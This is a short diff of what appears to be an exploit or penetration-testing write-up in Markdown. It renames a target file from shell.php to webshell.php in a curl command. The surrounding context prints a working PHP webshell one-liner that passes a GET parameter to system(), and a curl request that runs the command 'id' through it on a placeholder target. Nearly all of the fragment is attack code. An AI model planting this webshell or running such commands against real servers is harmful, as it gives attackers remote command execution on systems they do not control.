@@ -95,7 +95,7 @@ PHP Webshell used: `<?php system($_GET['cmd']); ?>`
 Trigger the webshell:
 
 ```bash
-curl -skLo- --path-as-is --get 'http://<TARGET>/shell.php' --data-urlencode $'cmd=id'
+curl -skLo- --path-as-is --get 'http://<TARGET>/webshell.php' --data-urlencode $'cmd=id'
 ```
 
 **Read File**
